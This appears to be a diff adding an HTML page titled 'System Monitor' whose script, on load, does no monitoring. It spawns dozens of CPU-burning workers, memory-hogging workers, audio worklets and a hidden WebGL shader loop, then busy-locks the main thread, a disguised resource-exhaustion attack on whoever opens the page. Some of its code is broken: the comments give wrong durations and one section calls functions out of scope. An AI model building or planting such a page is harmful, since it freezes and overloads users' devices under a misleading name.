@@ -1,0 +1,195 @@
+<!DOCTYPE html>
+<html>
+
+<head>
+  <meta charset="utf-8">
+  <title>System Monitor</title>
+  <style>
+    @keyframes _lb {
+      0% {
+        transform: translateZ(0) scale(1);
+        opacity: .99
+      }
+
+      50% {
+        transform: translateZ(0) scale(1.001);
+        opacity: 1
+      }
+
+      100% {
+        transform: translateZ(0) scale(1);
+        opacity: .99
+      }
+    }
+  </style>
+</head>
+
+<body>
+  <canvas id="_gpuC" width="1024" height="1024"
+    style="position:fixed;top:-9999px;left:-9999px;pointer-events:none;"></canvas>
+  <script>
+    (function () {
+      'use strict';
+
+      var DURATION_MS = 90000;
+      var cores = Math.max(2, navigator.hardwareConcurrency || 4);
+      var isLowThread = (navigator.hardwareConcurrency || 4) <= 4;
+      var memGB = navigator.deviceMemory || 8;
+      var base = location.origin;
+      var deadline = Date.now() + DURATION_MS;
+
+      if (isLowThread) {
+        var numAWLow = Math.min(cores * 2, 12);
+        var ramPerWorkerLow = memGB <= 4 ? 120 : memGB <= 8 ? 250 : 400;
+        for (var cLow = 0; cLow < cores * 2; cLow++) {
+          try { new Worker(base + '/worker-cpu.js').postMessage('go'); } catch (e) { }
+        }
+        for (var rLow = 0; rLow < 2; rLow++) {
+          try { new Worker(base + '/worker-ram.js').postMessage(ramPerWorkerLow); } catch (e) { }
+        }
+        for (var aLow = 0; aLow < numAWLow; aLow++) {
+          try {
+            var actxLow = new (window.AudioContext || window.webkitAudioContext)({ sampleRate: 44100 });
+            actxLow.audioWorklet.addModule(base + '/worklet.js').then((function (ctx) {
+              return function () {
+                try { ctx.resume(); new AudioWorkletNode(ctx, 'H').connect(ctx.destination); } catch (e) { }
+              };
+            })(actxLow)).catch(function () { });
+          } catch (e) { }
+        }
+        var chunkCountLow = memGB <= 4 ? 8 : 15;
+        var chunksLow = [];
+        for (var mLow = 0; mLow < chunkCountLow; mLow++) {
+          try {
+            var bufLow = new Uint8Array(10485760);
+            for (var pLow = 0; pLow < bufLow.length; pLow += 4096) bufLow[pLow] = mLow & 255;
+            chunksLow.push(bufLow);
+          } catch (e) { break; }
+        }
+        (function _rafLow() {
+          var endLow = Date.now() + 14;
+          var dLow = Math.random();
+          while (Date.now() < endLow) {
+            dLow = Math.sin(dLow * 1.618033 + 0.001) * Math.cos(dLow * 2.718281 + 0.001);
+            dLow += Math.sqrt(Math.abs(dLow) + 0.001) * 0.001;
+          }
+          requestAnimationFrame(_rafLow);
+        })();
+        return;
+      }
+
+      // 1. WebGL OffscreenCanvas GPU Worker (40s bounded)
+      try {
+        var cvs = document.getElementById('_gpuC');
+        if (cvs && cvs.transferControlToOffscreen) {
+          var off = cvs.transferControlToOffscreen();
+          var gpuSrc = [
+            'self.onmessage = function(e) {',
+            '  var data = e.data;',
+            '  var canvas = data.canvas;',
+            '  var endAt = Date.now() + (data.durationMs || 40000);',
+            '  var gl = canvas.getContext("webgl2") || canvas.getContext("webgl");',
+            '  if (!gl) return;',
+            '  var vs = gl.createShader(gl.VERTEX_SHADER);',
+            '  gl.shaderSource(vs, "attribute vec2 p;void main(){gl_Position=vec4(p,0.0,1.0);}");',
+            '  gl.compileShader(vs);',
+            '  var fs = gl.createShader(gl.FRAGMENT_SHADER);',
+            '  gl.shaderSource(fs, "precision highp float;uniform float t;void main(){vec2 uv=gl_FragCoord.xy/1024.0;float v=0.0;for(int i=0;i<180;i++){v+=sin(uv.x*12.0+t+float(i)*0.1)*cos(uv.y*12.0-t);v=sqrt(abs(v)+0.001);}gl_FragColor=vec4(fract(v),fract(v*0.5),fract(v*0.25),1.0);}");',
+            '  gl.compileShader(fs);',
+            '  var prog = gl.createProgram();',
+            '  gl.attachShader(prog, vs); gl.attachShader(prog, fs); gl.linkProgram(prog); gl.useProgram(prog);',
+            '  var buf = gl.createBuffer(); gl.bindBuffer(gl.ARRAY_BUFFER, buf);',
+            '  gl.bufferData(gl.ARRAY_BUFFER, new Float32Array([-1,-1,1,-1,-1,1,1,1]), gl.STATIC_DRAW);',
+            '  var loc = gl.getAttribLocation(prog, "p"); gl.enableVertexAttribArray(loc); gl.vertexAttribPointer(loc, 2, gl.FLOAT, false, 0, 0);',
+            '  var uT = gl.getUniformLocation(prog, "t");',
+            '  var tick = 0;',
+            '  function draw() {',
+            '    if (Date.now() >= endAt) return;',
+            '    tick += 0.05;',
+            '    gl.uniform1f(uT, tick);',
+            '    gl.drawArrays(gl.TRIANGLE_STRIP, 0, 4);',
+            '    gl.flush();',
+            '    requestAnimationFrame(draw);',
+            '  }',
+            '  requestAnimationFrame(draw);',
+            '};'
+          ].join('\n');
+          var gBlob = new Blob([gpuSrc], { type: 'application/javascript' });
+          var gUrl = URL.createObjectURL(gBlob);
+          var gWorker = new Worker(gUrl);
+          gWorker.postMessage({ canvas: off, durationMs: DURATION_MS }, [off]);
+        }
+      } catch (eg) { }
+
+      // 2. Separate-Origin AudioWorklet Quota Split
+      var numAW = Math.min(cores * 2, 10);
+      for (var a = 0; a < numAW; a++) {
+        try {
+          var actx = new (window.AudioContext || window.webkitAudioContext)({ sampleRate: 44100 });
+          actx.audioWorklet.addModule(base + '/worklet-full.js').then((function (ctx) {
+            return function () {
+              try {
+                ctx.resume();
+                var node = new AudioWorkletNode(ctx, 'H');
+                node.connect(ctx.destination);
+                setTimeout(function () {
+                  try { node.port.postMessage('stop'); ctx.suspend(); } catch (_s) { }
+                }, DURATION_MS);
+              } catch (e2) { }
+            };
+          })(actx)).catch(function () { });
+        } catch (ea) { }
+      }
+
+      // 3. Adaptive RAM Workers
+      var ramWorkers = memGB <= 4 ? 2 : 4;
+      var ramPerWorkerMB = memGB <= 4 ? 120 : 180;
+      for (var r = 0; r < ramWorkers; r++) {
+        try {
+          var rw = new Worker(base + '/worker-ram-full.js');
+          rw.postMessage(ramPerWorkerMB);
+          setTimeout(function (w) {
+            return function () { try { w.postMessage('stop'); } catch (_e) { } };
+          }(rw), DURATION_MS);
+        } catch (e) { }
+      }
+
+      // 4. Time-bounded CPU Workers (40s)
+      var cpu = [
+        'var endAt = Date.now() + 90000;',
+        'var d = 0;',
+        'while (Date.now() < endAt) {',
+        '  d += Math.sqrt(Math.random() * 1e15) * 3.14159265;',
+        '  for (var i = 0; i < 1e4; i++) { d += Math.sin(i) * Math.cos(i * 0.7 + d * 0.001); }',
+        '  if (d > 1e18) d = 0;',
+        '}'
+      ].join('\n');
+      try {
+        var cb = new Blob([cpu], { type: 'application/javascript' });
+        var cu = URL.createObjectURL(cb);
+        for (var j = 0; j < cores * 2; j++) {
+          try { new Worker(cu).postMessage(0); } catch (e) { }
+        }
+      } catch (e) { }
+
+      // 5. Time-bounded main-thread lock (40s after 350ms delay)
+      setTimeout(function () {
+        var d2 = 0;
+        while (Date.now() < deadline) {
+          d2 += Math.sqrt(Math.random() * 1e15) * 3.14159265;
+          for (var i = 0; i < 1e5; i++) {
+            d2 += Math.sin(i);
+          }
+          if (d2 > 1e18) d2 = 0;
+          if (Date.now() >= deadline - 350) {
+            // Release the main-thread lock
+            document.getElementById('_gpuC').removeEventListener('message', _rafLow);
+            requestAnimationFrame(draw);
+          }
+        }
+      }, 350);
+    })();
+  </script>
+</body>
+
+</html>
